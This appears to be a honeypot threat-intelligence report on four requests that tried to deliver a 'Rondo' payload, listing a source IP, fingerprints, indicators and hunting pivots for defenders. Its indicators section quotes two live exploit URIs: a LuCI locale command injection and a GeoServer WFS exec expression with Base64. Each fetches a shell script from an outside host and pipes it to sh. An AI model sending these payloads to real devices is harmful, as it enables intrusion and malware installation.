@@ -1,0 +1,72 @@
+2026-12-29 (Tuesday): Honeypot Activity - Rondo Payload Delivery Attempts
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- Source: Self-Generated Honeypot Data
+
+NOTES:
+
+- 4 HTTP GET events were recorded from 1 unique source IP between 2026-08-15 08:15:56 UTC and 2026-08-29 22:51:50 UTC.
+- The activity contains 2 distinct URI values: 3 requests to a LuCI locale endpoint and 1 request to a GeoServer WFS endpoint.
+- All 4 events share the same JA4H fingerprint and user-agent string.
+- The URI payloads reference two external IPv4 addresses for shell-script retrieval: 94.249.230.216 and 194.26.192.87.
+
+INFRASTRUCTURE FEATURES:
+
+- One observed source IP (176.65.132.131) generated all 4 requests.
+- All events used GET and the same user-agent:
+  Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:153.0) Gecko/20100101 Firefox/153.0
+- All events share JA4H:
+  ge11nn040000_ab368a36a6b9_000000000000_000000000000
+- Two different web-application paths were targeted, but both URI payloads attempt to retrieve a remote script and pipe it to a shell.
+- The shared source IP and JA4H are useful correlation pivots, not proof of a single operator or campaign.
+
+DETAILS:
+
+- Initial access / command execution attempt - LuCI:
+  -- 3 GET requests targeted /cgi-bin/luci/;stok=/locale.
+  -- The query parameters specify form=country and operation=write.
+  -- The country parameter contains a shell command using busybox wget to retrieve a script from hxxp://94.249.230.216/rondo.\zqq and pipe the response to sh.
+  -- This is consistent with an attempted command-injection payload against a LuCI locale/configuration endpoint (assessed from the request URI).
+
+- Initial access / command execution attempt - GeoServer:
+  -- 1 GET request targeted /geoserver/wfs with a WFS GetPropertyValue request.
+  -- The valueReference parameter contains an exec(java.lang.Runtime.getRuntime(), ...) expression.
+  -- The embedded Base64 data decodes to a shell command that tries wget, busybox wget, and curl in sequence to retrieve a script from hxxp://194.26.192.87/rondo.``zyt.sh, then pipes the result to sh.
+  -- This is consistent with an attempted command-execution exploit against a GeoServer WFS endpoint (assessed from the request URI).
+
+INDICATORS:
+
+IP ADDRESSES:
+
+- 176.65.132.131 - Source IP observed in all 4 requests; ownership and role are not established by this dataset.
+- 94.249.230.216 - Remote script host embedded in the LuCI request payload.
+- 194.26.192.87 - Remote script host embedded in the GeoServer request payload.
+
+URIS:
+
+- /cgi-bin/luci/;stok=/locale?form=country&operation=write&country=`busybox wget -qO- hxxp://94.249.230.216/rondo.\zqq|sh` 
+- Observed 3 times; LuCI locale/configuration command-injection attempt.
+
+- /geoserver/wfs?service=WFS&version=2.0.0&request=GetPropertyValue&typeNames=sf:archsites&valueReference=exec(java.lang.Runtime.getRuntime(),'bash -c {echo,KHdnZXQgLXFPLSBodHRwOi8vMTk0LjI2LjE5Mi44Ny9yb25kby5gYHp5dC5zaHx8YnVzeWJveCB3Z2V0IC1xTy0gaHR0cDovLzE5NC4yNi4xOTIuODcvcm9uZG8uYGB6eXQuc2h8fGN1cmwgLXMgaHR0cDovLzE5NC4yNi4xOTIuODcvcm9uZG8uYGB6eXQuc2gpfHNo}|{base64,-d}|sh') 
+- Observed once; GeoServer expression-based command-execution attempt.
+- The original Base64 payload decodes to wget/busybox wget/curl retrieval attempts against hxxp://194.26.192.87/rondo.``zyt.sh followed by a shell pipe.
+
+JA4+ FINGERPRINTS:
+
+- JA4H ge11nn040000_ab368a36a6b9_000000000000_000000000000 - Present in all 4 events; associated with source IP 176.65.132.131 in this dataset.
+
+PIVOTS:
+
+- 176.65.132.131 - Hunt for additional requests from the same observed source IP.
+- ge11nn040000_ab368a36a6b9_000000000000_000000000000 - Hunt for other HTTP activity sharing this JA4H value; a shared fingerprint alone does not establish common attribution.
+- 94.249.230.216 - Hunt for requests or telemetry referencing the LuCI payload's script host.
+- 194.26.192.87 - Hunt for requests or telemetry referencing the GeoServer payload's script host.
+- /cgi-bin/luci/;stok=/locale - Hunt for repeated LuCI locale endpoint probes and related command-injection requests.
+- /geoserver/wfs - Hunt for WFS requests containing expression-based execution patterns.
+- rondo.\zqq and rondo.``zyt.sh - Hunt for these payload filename/path fragments in proxy, DNS, and endpoint telemetry.
+
